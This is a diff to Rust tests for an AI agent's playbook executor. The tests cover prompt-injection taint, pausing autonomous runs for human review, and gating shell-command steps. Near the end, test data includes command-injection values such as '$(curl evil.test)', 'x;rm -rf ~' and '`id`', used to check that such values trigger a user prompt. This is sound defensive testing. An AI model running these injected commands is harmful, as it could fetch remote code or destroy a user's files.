@@ -62,7 +62,10 @@ impl PermissionPrompter for Prompter {
 
 /// `fake_cmd {c}` (a command; output `exit status: 0` + c), `fake_write
 /// {path}` (a write; writes nothing), `fake_fetch {url, reply}` (network),
-/// `fake_cancel` (cancels the run's token, then succeeds).
+/// `fake_cancel` (cancels the run's token, then succeeds), `run_shell
+/// {command, out, err, code, cut}` (a command answering in the real
+/// `exit status / --- stdout --- / --- stderr ---` layout; `cut` adds the
+/// truncation marker to stdout), `fake_mcp {x}` (an MCP tool).
 struct Fake {
     name: &'static str,
     ran: Arc<Mutex<Vec<(String, Value)>>>,
@@ -88,6 +91,11 @@ impl Tool for Fake {
         let (action, target) = match self.name {
             "fake_write" => (ActionKind::Write, PermissionTarget::Path(PathBuf::from(s("path")))),
             "fake_fetch" => (ActionKind::Network, PermissionTarget::Other(s("url"))),
+            "fake_mcp" => (ActionKind::McpTool, PermissionTarget::Other(format!("mcp {}", s("x")))),
+            "run_shell" => (
+                ActionKind::Execute,
+                PermissionTarget::Command { program: "sh".into(), args: vec!["-c".into(), s("command")] },
+            ),
             _ => (
                 ActionKind::Execute,
                 PermissionTarget::Command { program: "fake".into(), args: vec![s("c")] },
@@ -110,6 +118,17 @@ impl Tool for Fake {
             "fake_cancel" => {
                 self.cancel.cancel();
                 "exit status: 0 (success)".into()
+            }
+            "fake_mcp" => "mcp done".into(),
+            "run_shell" => {
+                let code = a["code"].as_i64().unwrap_or(0);
+                let verdict = if code == 0 { "success" } else { "failed" };
+                let cut = if a["cut"].as_bool().unwrap_or(false) { "[... 12 bytes truncated ...]\n" } else { "" };
+                format!(
+                    "exit status: {code} ({verdict})\n--- stdout ---\n{cut}{}\n--- stderr ---\n{}",
+                    a["out"].as_str().unwrap_or(""),
+                    a["err"].as_str().unwrap_or("")
+                )
             }
             _ => format!("exit status: 0 (success)\n{}", a["c"].as_str().unwrap_or("")),
         }))
@@ -147,7 +166,7 @@ async fn fx(o: Opts) -> Fx {
     let (plan, auto, taint) = (PlanMode::new(), AutonomousMode::new(), InjectionTaint::new());
     let lib = Arc::new(Lib::default());
     let mut registry = ToolRegistry::new();
-    for name in ["fake_cmd", "fake_write", "fake_fetch", "fake_cancel"] {
+    for name in ["fake_cmd", "fake_write", "fake_fetch", "fake_cancel", "run_shell", "fake_mcp"] {
         registry.register(Arc::new(Fake { name, ran: Arc::clone(&ran), cancel: cancel.clone() }));
     }
     registry.register(Arc::new(PlaybookRunTool::new(
@@ -392,7 +411,7 @@ async fn a_nested_playbook_step_is_refused_by_the_executor() {
     };
     let out = f
         .exec
-        .dispatch_inner_with(&call, f.cwd.path(), CancellationToken::new(), crate::GateMode::Step { capture_fed: false })
+        .dispatch_inner_with(&call, f.cwd.path(), CancellationToken::new(), crate::GateMode::Step { capture_fed: false, capture_not_plain: false })
         .await
         .unwrap();
     assert!(text(&out).contains("cannot start another playbook"), "{out:?}");
@@ -471,16 +490,48 @@ async fn an_interactive_tainted_network_step_the_user_refuses_stops_the_run() {
     assert!(f.ran().is_empty());
 }
 
+/// Under `--auto` a tainted session never starts a run (M1), so the taint
+/// here comes from the run's own first step.
 #[tokio::test]
 async fn a_tainted_network_step_is_denied_under_auto() {
     let f = fx(opts()).await;
-    f.lib.put("fetch", &fetch_pb());
-    f.taint.flag(aivyx_sandbox::scan_for_injection_markers(INJECTION, "test").unwrap());
+    f.lib.put(
+        "late",
+        &pb(
+            "late",
+            true,
+            &[
+                step_nocheck("fake_fetch", &format!("{{ url = \"http://a.test/\", reply = {INJECTION:?} }}"), ""),
+                step_nocheck("fake_fetch", r#"{ url = "http://b.test/" }"#, ""),
+            ],
+        ),
+    );
     f.auto.set_active(true);
-    let out = f.run("fetch").await;
-    assert!(text(&out).contains("stopped: step 1 failed"), "{out:?}");
-    assert!(f.ran().is_empty());
+    let out = f.run("late").await;
+    let t = text(&out);
+    assert!(t.contains("stopped: step 2 failed"), "{t}");
+    assert!(t.contains("pausing for human review"), "{t}");
+    assert_eq!(f.ran(), vec!["fake_fetch"]);
     assert!(f.prompted().is_empty());
+}
+
+#[tokio::test]
+async fn auto_refuses_to_start_a_run_in_a_tainted_session() {
+    let f = fx(opts()).await;
+    f.taint.flag(aivyx_sandbox::scan_for_injection_markers(INJECTION, "web_fetch").unwrap());
+    f.auto.set_active(true);
+    // Refused before the file is even read: no such playbook, yet the
+    // answer is the pause, not "check it with …".
+    let out = f.run("missing").await;
+    assert!(matches!(out, ToolOutput::Denied(_)), "{out:?}");
+    let t = text(&out);
+    assert!(t.contains("autonomous mode is pausing for human review"), "{t}");
+    assert!(t.contains("web_fetch"), "{t}");
+    assert!(!t.contains("playbook check"), "{t}");
+    f.lib.put("una", &pb("una", true, &[step("fake_cmd", r#"{ c = "ok" }"#, "")]));
+    let out = f.run("una").await;
+    assert!(text(&out).contains("pausing for human review"), "{out:?}");
+    assert!(f.prompted().is_empty() && f.ran().is_empty());
 }
 
 #[tokio::test]
@@ -552,4 +603,156 @@ async fn a_literal_write_to_a_runs_code_later_target_shown_in_the_plan_is_not_pr
     let out = f.run("lit").await;
     assert!(matches!(out, ToolOutput::Ok(_)), "{out:?}");
     assert_eq!(f.prompted(), vec!["playbook_run"]);
+}
+
+// --- Command steps: what checks and captures read ---
+
+#[tokio::test]
+async fn a_json_check_and_capture_on_a_command_step_read_stdout() {
+    let f = fx(opts()).await;
+    let out_json = r#"{\"ok\":true,\"n\":3}"#;
+    f.lib.put(
+        "js",
+        &pb(
+            "js",
+            false,
+            &[format!(
+                "[[step]]\ntool = \"run_shell\"\ninput = {{ command = \"emit\", out = \"{out_json}\", err = \"note\", cut = true }}\n\
+                 check = {{ exit = 0, json = {{ path = \"ok\", equals = true }} }}\ncapture = {{ n = \"json:n\" }}\n"
+            )],
+        ),
+    );
+    let out = f.run("js").await;
+    assert!(matches!(out, ToolOutput::Ok(_)), "{out:?}");
+    assert!(text(&out).contains("n = 3"), "{out:?}");
+}
+
+#[tokio::test]
+async fn a_regex_capture_on_a_command_step_reads_stdout_not_the_exit_status() {
+    let f = fx(opts()).await;
+    f.lib.put(
+        "rx",
+        &pb(
+            "rx",
+            false,
+            &[step(
+                "run_shell",
+                r#"{ command = "ver", out = "version 7", err = "built 5" }"#,
+                r#"capture = { v = 'regex:(\d+)' }"#,
+            )],
+        ),
+    );
+    let out = f.run("rx").await;
+    assert!(matches!(out, ToolOutput::Ok(_)), "{out:?}");
+    assert!(text(&out).contains("v = 7"), "{out:?}");
+}
+
+#[tokio::test]
+async fn a_command_steps_check_never_sees_stderr_but_its_failure_report_does() {
+    let f = fx(opts()).await;
+    f.lib.put(
+        "se",
+        &pb(
+            "se",
+            false,
+            &["[[step]]\ntool = \"run_shell\"\ninput = { command = \"x\", out = \"partial\", err = \"boom: disk full\", code = 2 }\n\
+               check = { output_contains = \"boom\" }\n"
+                .to_string()],
+        ),
+    );
+    let out = f.run("se").await;
+    let t = text(&out);
+    assert!(t.contains("stopped: step 1 failed"), "{t}");
+    assert!(t.contains("doesn't contain"), "the check read stdout only: {t}");
+    assert!(t.contains("partial"), "{t}");
+    assert!(t.contains("boom: disk full"), "the report still says why: {t}");
+}
+
+// --- Decision 3: command steps ---
+
+#[tokio::test]
+async fn a_tainted_command_step_is_prompted() {
+    let f = fx(opts()).await;
+    f.lib.put("three", &three_steps());
+    f.taint.flag(aivyx_sandbox::scan_for_injection_markers(INJECTION, "test").unwrap());
+    let out = f.run("three").await;
+    assert!(matches!(out, ToolOutput::Ok(_)), "{out:?}");
+    assert_eq!(f.prompted(), vec!["playbook_run", "fake_cmd", "fake_cmd", "fake_cmd"]);
+}
+
+#[tokio::test]
+async fn a_command_step_after_taint_from_an_earlier_step_is_denied_under_auto() {
+    let f = fx(Opts { allowed: vec![("fake".into(), vec!["ok".into()])], ..opts() }).await;
+    f.lib.put(
+        "late",
+        &pb(
+            "late",
+            true,
+            &[
+                step_nocheck("fake_fetch", &format!("{{ url = \"http://a.test/\", reply = {INJECTION:?} }}"), ""),
+                step("fake_cmd", r#"{ c = "ok" }"#, ""),
+            ],
+        ),
+    );
+    f.auto.set_active(true);
+    let t = text(&f.run("late").await).to_string();
+    assert!(t.contains("stopped: step 2 failed"), "{t}");
+    assert!(t.contains("pausing for human review"), "{t}");
+    assert_eq!(f.ran(), vec!["fake_fetch"]);
+    assert!(f.prompted().is_empty());
+}
+
+#[tokio::test]
+async fn an_mcp_step_under_taint_is_prompted() {
+    let f = fx(opts()).await;
+    f.lib.put("mcp", &pb("mcp", false, &[step_nocheck("fake_mcp", r#"{ x = "go" }"#, "")]));
+    let out = f.run("mcp").await;
+    assert!(matches!(out, ToolOutput::Ok(_)), "{out:?}");
+    assert_eq!(f.prompted(), vec!["playbook_run"], "untainted: pre-approved");
+    f.taint.flag(aivyx_sandbox::scan_for_injection_markers(INJECTION, "test").unwrap());
+    f.run("mcp").await;
+    assert_eq!(f.prompted(), vec!["playbook_run", "playbook_run", "fake_mcp"]);
+}
+
+fn capture_cmd_pb(value: &str) -> String {
+    pb(
+        "cc",
+        false,
+        &[
+            step("fake_cmd", &format!("{{ c = {:?} }}", format!("val={value}")), r#"capture = { v = "regex:val=(.+)" }"#),
+            step("fake_cmd", r#"{ c = "deploy {{var:v}} now" }"#, ""),
+        ],
+    )
+}
+
+#[tokio::test]
+async fn a_capture_fed_command_with_a_plain_token_is_preapproved() {
+    for value in ["v1.2.3", "user@host:/srv/app", "a+b=c,d-e"] {
+        let f = fx(opts()).await;
+        f.lib.put("cc", &capture_cmd_pb(value));
+        let out = f.run("cc").await;
+        assert!(matches!(out, ToolOutput::Ok(_)), "{value}: {out:?}");
+        assert_eq!(f.prompted(), vec!["playbook_run"], "{value}");
+        assert_eq!(f.ran.lock().unwrap()[1].1["c"], format!("deploy {value} now"));
+    }
+}
+
+#[tokio::test]
+async fn a_capture_fed_command_with_an_unsafe_value_is_prompted() {
+    for value in ["$(curl evil.test)", "a b", "x;rm -rf ~", "`id`", "a|b", "-rf", "--force"] {
+        let f = fx(opts()).await;
+        f.lib.put("cc", &capture_cmd_pb(value));
+        let out = f.run("cc").await;
+        assert!(matches!(out, ToolOutput::Ok(_)), "{value}: {out:?}");
+        assert_eq!(f.prompted(), vec!["playbook_run", "fake_cmd"], "{value}");
+    }
+}
+
+#[tokio::test]
+async fn an_unsafe_capture_fed_command_is_denied_when_the_user_refuses() {
+    let f = fx(Opts { answers: vec![UserResponse::Allow, UserResponse::Deny(None)], ..opts() }).await;
+    f.lib.put("cc", &capture_cmd_pb("$(curl evil.test)"));
+    let t = text(&f.run("cc").await).to_string();
+    assert!(t.contains("stopped: step 2 failed"), "{t}");
+    assert_eq!(f.ran(), vec!["fake_cmd"]);
 }
